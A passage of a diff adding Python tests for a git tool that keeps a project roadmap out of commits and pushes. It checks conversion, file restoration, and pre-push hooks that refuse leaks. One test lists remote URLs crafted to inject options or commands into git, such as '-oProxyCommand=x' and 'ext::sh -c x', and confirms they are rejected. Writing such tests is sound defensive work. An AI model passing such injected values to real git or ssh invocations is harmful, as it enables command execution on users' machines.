+        done = ask(script, root, *args)
+        assert "is a git repository" in done.stderr and not ran.exists(), done
+        assert done.returncode == (args != ["--list"]), "never taken for saved"
+
+    # nothing but a save and files of the roadmap
+    shutil.rmtree(planted)
+    for args in (["--since", "--output=x"], ["--since", "HEAD"], ["--put-back", save]):
+        assert ask(script, root, *args).returncode == 2, args
+    for args in (["--since", "0" * 40], ["--put-back", save, "../outside"], ["--put-back", save, "code.pyc"]):
+        done = ask(script, root, *args)
+        assert done.returncode == 1 and "Traceback" not in done.stderr, done
+    # the sandbox of Codex, or another session: not compared, and not said to be the same
+    (sheets / "a.md").write_text("planted\n")
+    (root / ".git/azimut/index.lock").touch()
+    done = ask(script, root, "--since", save)
+    assert done.returncode == 1 and not done.stdout and "cannot be written" in done.stderr, done
+
+
+def check_commit_local(repo: Repo) -> None:
+    """The roadmap is no longer committed once it is local, and the commits still follow it."""
+    root, dev = repo.root, "docs(roadmap): an idea"
+    (root / "roadmap.toml").write_text(ROADMAP)
+    repo.git("add", ".")
+    repo.commit("chore: start")
+    repo.git("checkout", "-b", "dev")
+    install_hook(root, speak("en"))
+    # not converted yet, even with the line of .gitignore already there
+    assert repo.commit(dev)
+    (root / ".gitignore").write_text("/roadmap.toml\n/roadmap/\n/azimut.toml\n")
+    assert repo.commit(dev)
+    # its worktrees have their own
+    tree = root / ".git" / "tree"
+    repo.git("worktree", "add", "-b", "feature/x", str(tree))
+    (tree / "roadmap.toml").write_text('[[feature]]\nid = "x"\n')
+    assert repo.git("-C", str(tree), "commit", "--allow-empty", "-m", "feat(x): a")
+    repo.git("worktree", "remove", "--force", str(tree))
+
+    repo.git("rm", "-q", "--cached", "roadmap.toml")
+    repo.git("add", ".gitignore")
+    assert repo.commit("chore: keep the roadmap out of git")
+    call = ["git", "-c", "user.name=t", "-c", "user.email=t@t", "commit", "--allow-empty", "-m", dev]
+    done = subprocess.run(call, check=False, cwd=root, capture_output=True, text=True)
+    assert done.returncode and "--save" in done.stderr, done
+    assert repo.commit("chore: something else")
+
+    # the ids come from the main folder, whatever an old commit put in the worktree
+    repo.git("worktree", "add", "-b", "feature/agenda", str(tree))
+    for old in (False, True):
+        if old:
+            ask(Path(__file__).parent, root, "--save", "x")
+            (tree / "roadmap.toml").write_text('[[feature]]\nid = "nowhere"\n')
+        assert repo.git("-C", str(tree), "commit", "--allow-empty", "-m", "feat(agenda): a")
+        assert not repo.git("-C", str(tree), "commit", "--allow-empty", "-m", "feat(nowhere): a")  # fmt: skip
+
+
+def check_push(repo: Repo) -> None:
+    """No commit that holds a file of a local roadmap leaves the machine."""
+    root, sheet = repo.root, repo.root / "roadmap" / "photos.md"
+
+    def push(*args: str, tree: Path = root) -> str:
+        """Push, and return what refused it: nothing when it went."""
+        done = subprocess.run(
+            ["git", "push", *args], check=False, cwd=tree, capture_output=True, text=True
+        )  # fmt: skip
+        assert not done.returncode or "Push refused" in done.stderr, done
+        return done.stderr if done.returncode else ""
+
+    def commit_sheet(name: str = "roadmap/photos.md") -> None:
+        (root / name).parent.mkdir(exist_ok=True)
+        (root / name).write_text("secret\n")
+        assert repo.git("add", "-f", name) and repo.commit("chore: a sheet")
+
+    def remove_sheet() -> None:
+        assert repo.git("rm", "-rq", "--cached", "roadmap") and repo.commit("chore: gone")
+
+    for name in ("origin", "new", "empty"):
+        repo.git("init", "-q", "--bare", str(root / ".git" / name))
+    repo.git("remote", "add", "origin", str(root / ".git" / "origin"))
+    install_hook(root, speak("en"))
+    repo.commit("chore: start")
+    assert not push("origin", "main"), "no roadmap at all"
+
+    ignore_roadmap(repo)
+    (root / "roadmap.toml").write_text(ROADMAP)
+    assert not push("origin", "main"), "on the disk only"
+
+    # committed then removed
+    repo.git("checkout", "-b", "feature/photos")
+    commit_sheet()
+    commit_sheet("azimut.toml")
+    remove_sheet()
+    repo.git("rm", "-q", "--cached", "azimut.toml")
+    repo.commit("chore: gone too")
+    said = push("origin", "feature/photos")
+    assert "2 files of the roadmap are in the commits to send" in said, said
+    assert "(roadmap/photos.md, azimut.toml)" in said and "git rebase" in said, said
+    assert push("origin", "HEAD~0:refs/heads/other"), "under another name"
+    # whatever the settings of the user
+    repo.git("config", "log.diffMerges", "first-parent")
+    # brought by a merged branch, itself without a trace of it at the end
+    repo.git("checkout", "main")
+    repo.commit("chore: more")
+    assert repo.git("merge", "--no-ff", "-m", "merge", "feature/photos")
+    assert not (sheet.exists() and repo.git("ls-files", "--error-unmatch", str(sheet)))
+    assert "2 files" in push("origin", "main")
+    # written in the merge itself
+    repo.git("checkout", "-b", "feature/merge", "origin/main")
+    repo.commit("chore: aside")
+    repo.git("checkout", "-b", "feature/evil", "origin/main")
+    repo.commit("chore: beside")
+    repo.git("merge", "--no-ff", "--no-commit", "feature/merge")
+    sheet.parent.mkdir(exist_ok=True)
+    sheet.write_text("secret\n")
+    repo.git("add", "-f", "roadmap")
+    repo.git("commit", "-m", "merge")
+    remove_sheet()
+    assert "1 file of the roadmap is" in push("origin", "feature/evil")
+    # hidden from git log by a replaced commit, not from the push
+    repo.git("replace", "feature/evil", "origin/main")
+    assert push("origin", "feature/evil")
+    repo.git("replace", "-d", "feature/evil")
+
+    # in the very first commit, which has nothing to be compared with
+    repo.git("checkout", "--orphan", "feature/first")
+    commit_sheet()
+    remove_sheet()
+    assert "roadmap/photos.md" in push("origin", "feature/first")
+
+    # held by a tag, with or without a message, alone or among others
+    repo.git("tag", "light", "feature/photos")
+    repo.git("tag", "-a", "-m", "x", "heavy", "feature/photos")
+    repo.git("reset", "-q", "--hard")
+    repo.git("checkout", "main")
+    repo.git("reset", "-q", "--hard", "origin/main")
+    repo.commit("feat(agenda): clean")
+    for asked in (["light"], ["heavy"], ["main", "--tags"], ["main", "light"]):
+        assert push("origin", *asked), asked
+    assert not push("origin", "main"), "the clean branch goes"
+
+    # a branch deleted there sends nothing, even while a sheet is around
+    assert not push("--no-verify", "origin", "feature/photos")
+    assert not push("origin", "--delete", "feature/photos")
+
+    # already sent: not judged again, by its name or by its address
+    assert not push("--no-verify", "origin", "feature/photos:old")
+    repo.git("checkout", "-b", "feature/after", "feature/photos")
+    repo.commit("feat(agenda): after")
+    assert not push("origin", "feature/after")
+    repo.commit("feat(agenda): after again")
+    assert not push(str(root / ".git" / "origin"), "feature/after")
+
+    # a new repository gets the whole past, even under the name of the old one
+    said = push(str(root / ".git" / "new"), "feature/after")
+    assert "only the user can decide" in said and "git fetch --prune" in said, said
+    repo.git("remote", "set-url", "origin", str(root / ".git" / "empty"))
+    assert "only the user can decide" in push("origin", "feature/after")
+    assert not push(str(root / ".git" / "new"), "main"), "its past is clean"
+
+    # from a worktree without the line of .gitignore, the history says that it is local
+    (root / "roadmap.toml").write_text(ROADMAP)
+    ask(Path(__file__).parent, root, "--save", "x")
+    tree = root / ".git" / "tree"
+    repo.git("worktree", "add", "-b", "feature/tree", str(tree), "feature/photos")
+    repo.git("-C", str(tree), "rm", "-q", ".gitignore")
+    repo.git("-C", str(tree), "commit", "--no-verify", "-m", "chore: x")
+    assert "Push refused" in push(str(root / ".git" / "empty"), "feature/tree", tree=tree)
+    setting("lang").parent.mkdir(parents=True, exist_ok=True)
+    setting("lang").write_text("fr\n")
+    call = ["git", "push", str(root / ".git" / "empty"), "feature/tree"]
+    done = subprocess.run(call, check=False, cwd=tree, capture_output=True, text=True)
+    assert "Push refusé : 2 fichiers" in done.stderr, done
+    # nothing of all that got there
+    for name in ("new", "empty"):
+        call = ["git", "log", "--all", "--format=", "--name-only"]
+        held = subprocess.run(call, check=True, cwd=root / ".git" / name, capture_output=True)
+        assert b"photos" not in held.stdout and b"azimut" not in held.stdout, name
+
+
+def check_push_public(repo: Repo) -> None:
+    """A roadmap still committed goes only where not everyone can read it."""
+    root, asked = repo.root, repo.root / ".git" / "asked"
+    (root / "roadmap.toml").write_text(ROADMAP)
+    repo.git("add", ".")
+    repo.commit("docs(roadmap): start")
+    head = subprocess.run(
+        ["git", "rev-parse", "HEAD"], check=True, cwd=root, capture_output=True, text=True
+    ).stdout.strip()  # fmt: skip
+    # the host is never asked for real: a git that answers in its place, and tells how it was asked
+    fake = root / ".git" / "bin" / "git"
+    fake.parent.mkdir()
+    fake.write_text(
+        f"""#!/bin/sh
+case " $* " in *" ls-remote "*) ;; *) exec {shlex.quote(shutil.which("git"))} "$@" ;; esac
+{{ printf '%s\\n' "$@"; env; }} > {shlex.quote(str(asked))}
+eval "$ANSWER"
+"""
+    )
+    fake.chmod(0o755)
+    hook = root / ".git" / "pre-push"
+    text = Path(__file__).with_name("pre-push").read_text(encoding="utf-8")
+    assert "PATIENCE = 10 " in text
+    hook.write_text(text.replace("PATIENCE = 10 ", "PATIENCE = 1 "))
+    hook.chmod(0o755)
+    private = "echo \"fatal: could not read Username for 'x': terminal prompts disabled\" >&2; exit 128"
+    secrets = {"GIT_ASKPASS": "s3cret", "SSH_ASKPASS": "s3cret", "GIT_CONFIG_PARAMETERS": "'http.extraheader=s3cret'"}  # fmt: skip
+
+    def push(url: str, answer: str, sha: str = head) -> subprocess.CompletedProcess[str]:
+        asked.unlink(missing_ok=True)
+        path = {"PATH": f"{fake.parent}{os.pathsep}{os.environ['PATH']}", "ANSWER": answer}
+        return subprocess.run(
+            [hook, url, url], check=False, cwd=root, env=os.environ | secrets | path,
+            input=f"refs/heads/main {sha} refs/heads/main {'0' * 40}\n",
+            capture_output=True, text=True, timeout=20,
+        )  # fmt: skip
+
+    # the address is read on the web, without who pushes nor a password
+    web = "https://example.com/me/x.git"
+    for url, address in (
+        (web, web),
+        ("https://me:s3cret@example.com/me/x.git", web),
+        ("https://s3cret@example.com:8443/me/x.git", "https://example.com:8443/me/x.git"),
+        ("https://example.com/me/x.git?token=s3cret#s3cret", web),
+        ("http://me:s3cret@example.com/me/x.git", web),
+        ("ssh://git@example.com:22/me/x.git", web),
+        ("git@example.com:me/x.git", web),
+        ("example.com:/me/x.git", web),
+    ):
+        done = push(url, "exit 0")
+        assert done.returncode == 1 and f"Anyone can read {address}." in done.stderr, done
+        assert "1 file of the roadmap is" in done.stderr and "convert" in done.stderr
+        told = asked.read_text()
+        assert f"\nls-remote\n--\n{address}\n" in told, told
+        assert "s3cret" not in told + done.stderr, told
+        for line in ("credential.helper=", f"HOME={os.devnull}", "GIT_TERMINAL_PROMPT=0",
+                     "GIT_ALLOW_PROTOCOL=https", f"GIT_DIR={os.devnull}"):  # fmt: skip
+            assert f"\n{line}\n" in told, (line, told)
+        done = push(url, private)
+        assert done.returncode == 0 and not done.stderr, done
+
+    # no answer: it goes, and says so
+    for answer in ("exit 128", "echo 'fatal: unable to access' >&2; exit 128", "sleep 60"):
+        done = push("https://me:s3cret@example.com/me/x.git", answer)
+        assert done.returncode == 0 and f"Not checked whether anyone can read {web}" in done.stderr, done  # fmt: skip
+        assert "s3cret" not in done.stderr
+    # nothing to ask on the web, or an address made to be an option or a command
+    for url in ("-oProxyCommand=x", "--upload-pack=x", "-x@-y:z", "git@-oProxyCommand=x:me/x",
+                "ssh://-oProxyCommand=x/me", "https://-x/me", "ext::sh -c x", "file:///srv/x",
+                "/srv/x.git", "../x.git", "https://me:s3/cret@example.com/x", "https://a/b\nc"):  # fmt: skip
+        done = push(url, "exit 0")
+        assert done.returncode == 0 and not asked.exists(), (url, done)
+        assert "Not checked whether anyone can read this repository" in done.stderr
+        assert "s3" not in done.stderr
+
+    # nothing of the roadmap to send: nobody is asked
+    assert push(web, "exit 0", "0" * 40).returncode == 0 and not asked.exists()
+    repo.git("checkout", "--orphan", "bare")
+    repo.git("rm", "-q", "--cached", "roadmap.toml")
+    repo.commit("chore: code")
+    clean = (root / ".git/refs/heads/bare").read_text().strip()
+    done = push(web, "exit 0", clean)
+    assert done.returncode == 0 and not done.stderr and not asked.exists(), done
+    # what cannot be judged is not sent
+    assert push(web, private, "1" * 40).returncode
+
+
+def check_convert(repo: Repo) -> None:
+    """A project that commits its roadmap takes it out of git, and loses nothing after that."""
+    script, root, hub = Path(__file__).parent, repo.root, repo.root / ".git" / "hub"
+    sheet, ignore, code = root / "roadmap/agenda.md", root / ".gitignore", root / "code.txt"
+    trees = {name: root / ".git" / name for name in ("tree", "other", "halfway", "alone")}
+
+    def read(*args: str, tree: Path = root) -> str:
+        return subprocess.check_output(["git", "-C", str(tree), *args], text=True)
+
+    def state() -> tuple[object, ...]:
+        """What a conversion that stops must leave as it was."""
+        files = [file.read_bytes() for file in (ignore, sheet, root / "roadmap.toml", code)]
+        return files, read("status", "--porcelain"), read("for-each-ref"), (root / ".git/azimut").exists()  # fmt: skip
+
+    def blocked(why: str) -> None:
+        before = state()
+        done = ask(script, root, "--convert")
+        assert done.returncode == 1 and "Nothing was changed" in done.stderr, done
+        assert why in done.stderr and not done.stdout, (why, done)
+        assert state() == before, why
+
+    def write(text: bytes, message: str) -> None:
+        sheet.write_bytes(text)
+        assert repo.git("commit", "-qam", message), message
+
+    sheet.parent.mkdir()
+    (root / "roadmap.toml").write_text(ROADMAP)
+    sheet.write_bytes(b"first\n")
+    code.write_text("code\n")
+    ignore.write_bytes(b"*.log")
+    repo.git("add", ".")
+    repo.commit("chore: start")
+    assert "no dev branch" in ask(script, root, "--convert").stderr
+    repo.git("checkout", "-b", "dev")
+    write(b"second $Id$\r\n", "docs(roadmap): second")
+    # a remote that has everything, and a branch with code alone, begun before
+    repo.git("init", "-q", "--bare", "-b", "main", str(hub))
+    repo.git("remote", "add", "origin", str(hub))
+    assert repo.git("push", "-q", "-u", "origin", "main", "dev")
+    for name in ("other", "halfway", "alone"):
+        assert repo.git("clone", "-q", "-b", "dev", str(hub), str(trees[name]))
+    repo.git("checkout", "-b", "feature/couleurs", "main")
+    (root / "more.txt").write_text("more\n")
+    repo.git("add", "more.txt")
+    repo.commit("feat(couleurs): code alone")
+    assert repo.git("push", "-q", "origin", "feature/couleurs")
+
+    # told, as something to settle; and what is in the way is said before anything changes
+    told = ask(script, root, "--check", "--harness", "codex")
+    assert told.returncode == 1 and "still commits its roadmap" in told.stderr and "$azimut:convert" in told.stderr
+    blocked("dev is not the branch checked out")
+    repo.git("worktree", "add", "-q", str(trees["tree"]), "dev")
+    blocked(f"dev is checked out in {trees['tree']}")
+    (trees["tree"] / "roadmap/agenda.md").write_text("elsewhere\n")
+    blocked("changes of the roadmap are not committed in")
+    repo.git("worktree", "remove", "--force", str(trees["tree"]))
+    repo.git("checkout", "dev")
+    write(b"third\n", "docs(roadmap): third")
+    blocked("commits not pushed yet hold the roadmap (1,")
+    repo.git("push", "-q", "origin", "dev")
+    repo.git("checkout", "-b", "feature/agenda")
+    write(b"fourth\n", "feat(agenda): with its sheet")
+    repo.git("push", "-q", "origin", "feature/agenda")
+    repo.git("checkout", "dev")
+    blocked("commits that dev does not have (feature/agenda)")
+    repo.git("branch", "-D", "feature/agenda")
+    blocked("commits that dev does not have (origin/feature/agenda)")
+    repo.git("merge", "-q", "--no-ff", "-m", "merge", "origin/feature/agenda")
+    assert repo.git("push", "-q", "origin", "dev")
+    code.write_text("staged\n")
+    repo.git("add", "code.txt")
+    blocked("changes are staged")
+    repo.git("reset", "-q")
+    current = sheet.read_bytes()
+    sheet.write_text("only in the index\n")
+    assert repo.git("add", "roadmap/agenda.md")
+    sheet.write_bytes(current)
+    blocked("changes are staged")
+    assert read("show", ":roadmap/agenda.md") == "only in the index\n"
+    repo.git("reset", "-q")
+    ignore.write_bytes(b"*.tmp")
+    blocked(".gitignore has changes not committed")
+    ignore.write_bytes(b"*.log\nprivate-draft\n/roadmap.toml\n/roadmap/\n/azimut.toml\n")
+    blocked(".gitignore has changes not committed")
+    ignore.unlink()
+    ignore.symlink_to(sheet)
+    blocked(".gitignore is a link")
+    ignore.unlink()
+    ignore.write_bytes(b"*.log")
+    repo.git("init", "-q", str(root / "roadmap/inside"))
+    blocked("is a git repository")
+    shutil.rmtree(root / "roadmap/inside")
+
+    # a hook of the project refuses the commit: everything is as before
+    latest = b"not committed yet $Id$\r\n"
+    sheet.write_bytes(latest)
+    (root / "roadmap/new.md").write_text("new\n")
+    guard = root / ".git/hooks/pre-commit"
+    guard.parent.mkdir(exist_ok=True)
+    guard.write_text("#!/bin/sh\necho no commit today >&2\nexit 1\n")
+    guard.chmod(0o755)
+    os.environ |= {f"GIT_{who}_{what}": "t@t" for who in ("AUTHOR", "COMMITTER") for what in ("NAME", "EMAIL")}  # fmt: skip
+    blocked("no commit today")
+    guard.unlink()
+
+    # the work in progress is neither in the way nor in the commit
+    done = ask(script, root, "--convert")
+    assert done.returncode == 0 and not done.stderr and "on this disk only" in done.stdout, done
+    assert sheet.read_bytes() == latest and (root / "roadmap/new.md").read_text() == "new\n"
+    assert (root / "roadmap.toml").read_text() == ROADMAP and code.read_text() == "staged\n"
+    assert read("status", "--porcelain") == " M code.txt\n"
+    assert read("show", "--name-status", "--format=%s").split() == [
+        "chore:", "keep", "the", "roadmap", "out", "of", "git",
+        "M", ".gitignore", "D", "roadmap.toml", "D", "roadmap/agenda.md",
+    ]  # fmt: skip
+    assert ignore.read_text().startswith("*.log\n# Azimut"), "the last line was not ended"
+    assert list_saves(repo) == ["convert"]
+    told = ask(script, root, "--check").stderr
+    assert "commits its roadmap" not in told and "hook" not in told, told
+    head = read("rev-parse", "HEAD")
+    assert ask(script, root, "--convert").returncode == 0 and read("rev-parse", "HEAD") == head
+
+    # what comes next: main and back, the branch of before, a release, each one pushed
+    repo.git("checkout", "code.txt")
+
+    def back() -> None:
+        assert repo.git("checkout", "dev")
+        ask(script, root, "--list")
+        assert sheet.read_bytes() == latest and (root / "roadmap/new.md").exists()
+        assert not read("status", "--porcelain")
+
+    assert repo.git("push", "-q", "origin", "dev")
+    assert repo.git("checkout", "main") and sheet.read_bytes() == b"first\n"
+    back()
+    assert repo.git("checkout", "feature/couleurs")
+    assert repo.git("commit", "--allow-empty", "-m", "feat(couleurs): more")
+    assert repo.git("merge", "-q", "--no-edit", "dev") and repo.git("push", "-q", "origin", "feature/couleurs")
+    back()
+    assert repo.git("merge", "-q", "--no-ff", "-m", "merge", "feature/couleurs")
+    assert repo.git("push", "-q", "origin", "dev") and (root / "more.txt").exists()
+    assert repo.git("checkout", "main") and repo.git("merge", "-q", "--no-ff", "-m", "merge", "dev")
+    assert not read("ls-files", "roadmap.toml", "roadmap") and repo.git("push", "-q", "origin", "main")
+    back()
+
+    # another clone: pulling takes the files away, and it is told how to have them again
+    other = trees["other"]
+    assert repo.git("-C", str(other), "pull", "-q") and not (other / "roadmap.toml").exists()
+    assert ask(script, other, "--json", "--folders", str(other)).stdout == json.dumps({str(other): None})
+    assert ask(script, other, "--convert").returncode == 2
+    done = ask(script, other, "--list")
+    assert done.returncode == 2 and "comes back with: git -C" in done.stderr, done
+    subprocess.run(shlex.split(done.stderr.split("comes back with: ")[1]), check=True)
+    assert (other / "roadmap/agenda.md").read_bytes() == b"fourth\n", "the last one committed"
+    assert not ask(script, other, "--list").stderr and not read("status", "--porcelain", tree=other)
+
+    # stopped halfway, just before the commit: run again; and a pre-push of its own is kept
+    half = trees["halfway"]
+    repo.git("-C", str(half), "rm", "-rq", "--cached", "roadmap.toml", "roadmap")
+    (half / ".gitignore").write_text("*.log\n/roadmap.toml\n/roadmap/\n/azimut.toml\n")
+    push = half / ".git/hooks/pre-push"
+    push.parent.mkdir(exist_ok=True)
+    push.write_text("#!/bin/sh\n")
+    done = ask(script, half, "--convert")
+    assert done.returncode == 1 and "on this disk only" in done.stdout, done
+    assert f"add to {push}" in done.stderr and push.read_text() == "#!/bin/sh\n"
+    assert not read("ls-files", "roadmap.toml", "roadmap", tree=half)
+    assert (half / "roadmap/agenda.md").read_bytes() == b"second $Id$\r\n"
+
+    # no remote: nothing to push first; from a worktree, it is the main folder that converts
+    alone = trees["alone"]
+    repo.git("-C", str(alone), "remote", "remove", "origin")
+    repo.git("-C", str(alone), "commit", "-q", "--allow-empty", "-m", "chore: here")
+    (alone / "roadmap/agenda.md").write_text("here\n")
+    repo.git("-C", str(alone), "commit", "-qam", "docs(roadmap): here")
+    repo.git("-C", str(alone), "worktree", "add", "-q", "-b", "feature/x", str(trees["tree"]))
+    done = ask(script, trees["tree"], "--convert")
+    assert done.returncode == 0 and str(alone) in done.stdout, done
+    assert (alone / ".git/azimut/HEAD").exists() and (alone / "roadmap/agenda.md").read_text() == "here\n"  # fmt: skip
+    for who in ("AUTHOR", "COMMITTER"):
+        del os.environ[f"GIT_{who}_NAME"], os.environ[f"GIT_{who}_EMAIL"]
+
+
+def check_convert_untidy(repo: Repo) -> None:
+    """A real project converts: names with accents, hooks of its own, a worktree, a branch that goes on."""
+    script, root, hub = Path(__file__).parent, repo.root, repo.root / ".git" / "hub"
+    tree, other = (root / ".git" / name for name in ("à part", "autre poste"))
+    names = ("roadmap.toml", "roadmap/agenda.md", "roadmap/notes d'été.md", "roadmap/agenda__Écran d'accueil.png")
+    own = root / ".githooks"
+
+    def where(folder: Path) -> list[bytes]:
+        return [(folder / name).read_bytes() for name in names]
+
+    def push(ref: str, tree: Path = root) -> str:
+        call = ["git", "-C", str(tree), "push", "origin", ref]
+        done = subprocess.run(call, check=False, capture_output=True, text=True)
+        return done.stderr if done.returncode else ""
+
+    for name in names:
+        (root / name).parent.mkdir(exist_ok=True)
+        (root / name).write_text(ROADMAP if name == "roadmap.toml" else f"{name}\n")
+    (root / ".gitignore").write_bytes(b"*.png\r\nnode_modules/\r\n")
+    own.mkdir()
+    for name in ("commit-msg", "pre-push"):
+        (own / name).write_text("#!/bin/sh\nexit 0\n")
+        (own / name).chmod(0o755)
+    assert repo.git("add", "-f", ".") and repo.commit("chore: start") and repo.git("checkout", "-b", "dev")
+    repo.git("init", "-q", "--bare", "-b", "dev", str(hub))
+    repo.git("remote", "add", "origin", str(hub))
+    repo.git("config", "core.hooksPath", ".githooks")
+    repo.git("branch", "feature/agenda")
+    assert not push("dev") and not push("feature/agenda")
+    assert repo.git("clone", "-q", str(hub), str(other))
+    assert repo.git("worktree", "add", "-q", str(tree), "feature/agenda")
+    before = where(root)
+
+    # a sheet changed in a commit of no branch, that nobody would read any more
+    lone = root / ".git" / "lone"
+    assert repo.git("worktree", "add", "-q", "--detach", str(lone), "dev")
+    (lone / names[1]).write_text("alone\n")
+    assert repo.git("-C", str(lone), "commit", "-qnam", "docs(roadmap): alone")
+    done = ask(script, root, "--convert")
+    assert done.returncode == 1 and "commits that dev does not have" in done.stderr, done
+    assert repo.git("worktree", "remove", "--force", str(lone)) and where(root) == before
+
+    done = ask(script, root, "--convert")
+    assert done.returncode == 1 and "on this disk only" in done.stdout, done
+    assert where(root) == before
+    assert not azimut.git(root, "status", "--porcelain") and not azimut.git(root, "ls-files", *azimut.ROADMAP)
+    assert set(azimut.git_saves(root, "ls-tree", "-rz", "--name-only", "HEAD").split("\0")) == {*names, ""}
+    # the lines it gives, added as it says, are enough
+    for name, call in (("commit-msg", azimut.CALL), ("pre-push", azimut.CALL_PUSH)):
+        assert str(own / name) in done.stderr and call in done.stderr, done
+        (own / name).write_text(f"#!/bin/sh\n{call}exit 0\n")
+    assert ask(script, root, "--hook").returncode == 0
+    assert repo.git("commit", "-qam", "chore: call the hooks of Azimut") and not push("dev")
+    assert not repo.commit("feat(agenda): on dev")
+    assert not repo.commit("docs(roadmap): no longer")
+
+    # the branch begun before goes on in its worktree, takes dev, and carries no sheet
+    assert repo.git("-C", str(tree), "merge", "-q", "-m", "merge", "dev") and not (tree / "roadmap").exists()
+    assert repo.git("-C", str(tree), "commit", "--allow-empty", "-m", "feat(agenda): more")
+    assert not push("feature/agenda", tree)
+    (tree / "roadmap").mkdir()
+    (tree / names[2]).write_text("secret\n")
+    assert repo.git("-C", str(tree), "add", "-f", "roadmap")
+    assert repo.git("-C", str(tree), "commit", "-m", "feat(agenda): with a sheet")
+    said = push("feature/agenda", tree)
+    assert "Push refused" in said and names[2] in said, said
+    assert where(root) == before
+
+    # the clone on another disk gets the command that works with these names
+    assert repo.git("-C", str(other), "pull", "-q") and not (other / "roadmap.toml").exists()
+    done = ask(script, other, "--list")
+    subprocess.run(shlex.split(done.stderr.split("comes back with: ")[1]), check=True)
+    assert where(other) == before and ask(script, other, "--list").returncode == 0
+
+
+def check_sheets_back(repo: Repo) -> None:
+    """What git takes away comes back at the next call, which says so, roadmap.toml gone or not."""
+    script, root, sheet = Path(__file__).parent, repo.root, repo.root / "roadmap" / "agenda.md"
+    lost = []
+
+    def back(why: str) -> None:
+        """The sheet must be there again, as last saved, and the user told."""
+        done = ask(script, root, "--list")
+        if not (sheet.exists() and sheet.read_text() == "latest\n" and "put back" in done.stderr):
+            lost.append(f"{why}: {sheet.read_text() if sheet.exists() else 'gone'!r}, told {done.stderr!r}")  # fmt: skip
+        sheet.parent.mkdir(exist_ok=True)
+        sheet.write_text("latest\n")
+        assert ask(script, root, "--save", "again").returncode == 0
+
+    # a commit older than roadmap.toml, which already had a sheet
+    sheet.parent.mkdir()
+    sheet.write_text("old\n")
+    repo.git("add", ".")
+    assert repo.commit("chore: a sheet") and repo.git("tag", "old")
+    repo.git("checkout", "-b", "dev")
+    (root / "roadmap.toml").write_text(ROADMAP)
+    repo.git("add", ".")
+    repo.commit("chore: roadmap.toml")
+    assert ask(script, root, "--convert").returncode == 0
+    sheet.write_text("latest\n")
+    ask(script, root, "--save", "latest")
+    assert repo.git("checkout", "-q", "old") and repo.git("checkout", "-q", "dev")
+    back("a checkout of an old commit")
+
+    # committed by mistake, then taken out of the commits as the refused push asks
+    repo.git("checkout", "-q", "-b", "feature/agenda")
+    assert repo.git("add", "-f", "roadmap") and repo.commit("feat(agenda): with its sheet")
+    assert repo.commit("feat(agenda): more")
+    assert repo.git("rebase", "-q", "--onto", "HEAD~2", "HEAD~1")
+    back("a rebase")
+
+    # stopped after roadmap.toml was put back, before the sheets
+    (root / "roadmap.toml").unlink()
+    sheet.unlink()
+    sheet.parent.chmod(0o500)
+    try:
+        done = ask(script, root, "--list")
+        assert "will try again" in done.stderr, done
+    finally:
+        sheet.parent.chmod(0o755)
+    back("put back halfway")
+
+    # a branch from before the conversion changed the sheet: the merge leaves its old text
+    repo.git("checkout", "-q", "-B", "dev")
+    assert repo.git("checkout", "-q", "-b", "feature/late", "old")
+    sheet.write_text("from a colleague\n")
+    assert repo.git("commit", "-qam", "feat(agenda): late") and repo.git("checkout", "-q", "dev")
+    ask(script, root, "--list")
+    for settle in (("rm", "-q", "--cached"), ("rm", "-qf")):
+        assert not repo.git("merge", "--no-ff", "-m", "merge", "feature/late")
+        assert repo.git(*settle, "roadmap/agenda.md") and repo.git("commit", "-qm", "chore: merge")
+        back(f"a merge settled by {settle}")
+        repo.git("reset", "-q", "--hard", "HEAD^")
+    assert not lost, "\n".join(lost)
+
+    # the same text by ways HEAD does not tell, or changed on its way to the disk: at least said
+    repo.git("checkout", "-q", "-b", "feature/theirs", "dev")
+    (root / ".gitattributes").write_text("*.md text eol=crlf\n")
+    repo.git("add", ".gitattributes")
+    sheet.write_text("from a stranger\n")
+    assert repo.git("add", "-f", "roadmap") and repo.git("commit", "-qnm", "feat(agenda): theirs")
+    assert repo.git("tag", "crlf") and repo.git("rm", "-q", "--cached", ".gitattributes")
+    (root / ".gitattributes").unlink()
+    assert repo.git("commit", "-qn", "--amend", "--no-edit") and repo.git("checkout", "-qf", "dev")
+    ask(script, root, "--list")
+    time.sleep(1.1)  # git dates to the second: HEAD went through that commit before this save
+    ask(script, root, "--save", "later")
+    ways = {
+        "a squash": (("merge", "-q", "--squash", "feature/theirs"), ("rm", "-rq", "--cached", "roadmap")),
+        "a cherry-pick": (("cherry-pick", "-n", "feature/theirs"), ("restore", "--staged", "roadmap")),
+        "a merge that converts": (("merge", "-q", "--no-ff", "-m", "x", "crlf"), ("reset", "-q", "HEAD^")),
+        "a squash that converts": (("merge", "-q", "--squash", "crlf"), ("reset", "-q")),
+    }
+    for way, calls in ways.items():
+        assert sheet.read_text() == "latest\n", way
+        assert all(repo.git(*call) for call in calls), way
+        assert "stranger" in sheet.read_text(), way
+        done = ask(script, root, "--list")
+        assert "may have replaced it" in done.stderr and "stranger" in sheet.read_text(), (way, done)
+        assert not ask(script, root, "--list").stderr, "said once"
+        save = done.stderr.split("--put-back ")[1].split()[0]
+        assert ask(script, root, "--put-back", save, "roadmap/agenda.md").returncode == 0
+        (root / ".gitattributes").unlink(missing_ok=True)
+
+    # once told, what the user deletes stays deleted, and can be taken back
+    assert repo.git("checkout", "-q", "old") and repo.git("checkout", "-q", "dev")
+    assert "put back" in ask(script, root, "--list").stderr
+    time.sleep(1.1)  # git dates to the second
+    ask(script, root, "--save", "later")
+    sheet.unlink()
+    done = ask(script, root, "--list")
+    assert "No longer in the roadmap: roadmap/agenda.md" in done.stderr and not sheet.exists(), done
+    save = done.stderr.split("--put-back ")[1].split()[0]
+    assert ask(script, root, "--put-back", save, "roadmap/agenda.md").returncode == 0
+    assert sheet.read_text() == "latest\n"
+
+    # a commit that holds the roadmap again: told how to get out, not to push what is refused
+    assert repo.git("add", "-f", "roadmap") and repo.git("commit", "-qnm", "feat(agenda): oops")
+    done = ask(script, root, "--check")
+    assert "brought the roadmap back into git" in done.stdout + done.stderr, done
+    repo.git("remote", "add", "origin", str(root / ".git" / "nowhere"))
+    done = ask(script, root, "--convert")
+    assert done.returncode == 1 and "git rebase" in done.stderr and "push their branches" not in done.stderr, done
+
+
+def check_git_or_user(repo: Repo) -> None:
+    """What git did is told from what the user did, when HEAD does not say it plainly."""
+    script, root = Path(__file__).parent, repo.root
+    sheet, other = root / "roadmap" / "agenda.md", root / "roadmap" / "photos.md"
+    wrong = []
+
+    def look(why: str, *, kept: bool) -> None:
+        """The sheet must come back by the command given, or stay deleted by the user.
+
